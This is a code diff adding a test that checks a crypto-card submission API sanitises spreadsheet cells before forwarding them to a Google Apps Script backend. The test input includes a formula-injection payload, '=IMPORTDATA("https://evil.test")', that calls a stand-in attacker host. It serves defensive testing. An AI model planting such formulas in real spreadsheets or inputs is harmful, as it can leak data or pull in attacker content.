@@ -672,3 +672,39 @@ describe('POST /api/crypto-cards', () => {
     expect(body.code).toBe('UPSTREAM_FAILED');
   });
 });
+
+describe('POST /api/crypto-cards GAS path sanitizes spreadsheet cells', () => {
+  it('sends sanitized place/note to GAS but returns original display text in 201 record', async () => {
+    const gasUrl = 'https://script.google.com/macros/s/AKfycbx_test/exec';
+    const fetchMock = vi
+      .fn()
+      .mockResolvedValueOnce(new Response(JSON.stringify({ success: true }), { status: 200 }))
+      .mockResolvedValueOnce(new Response(JSON.stringify({ ok: true }), { status: 200 }));
+    const env: CryptoCardsApiEnv = {
+      TURNSTILE_SECRET_KEY: 'secret-key',
+      CRYPTO_CARDS_GAS_URL: gasUrl,
+      CRYPTO_CARDS_GAS_SECRET: 'gas-shared-secret',
+    };
+    const req = new Request('https://lab.larrykang.com/api/crypto-cards', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        issuer: 'Ether.fi',
+        card: 'VISA',
+        method: 'LINE Pay',
+        place: '=IMPORTDATA("https://evil.test")',
+        note: '+1+1',
+        ok: true,
+        turnstileToken: 'tok',
+      }),
+    });
+    const res = await handleCryptoCardsPost({ request: req, env, fetchFn: fetchMock });
+    expect(res.status).toBe(201);
+    const body = await res.json();
+    expect(body.record.place).toBe('=IMPORTDATA("https://evil.test")');
+    expect(body.record.note).toBe('+1+1');
+    const gasBody = JSON.parse(String(fetchMock.mock.calls[1][1].body));
+    expect(gasBody.place).toBe("'=IMPORTDATA(\"https://evil.test\")");
+    expect(gasBody.note).toBe("'+1+1");
+  });
+});
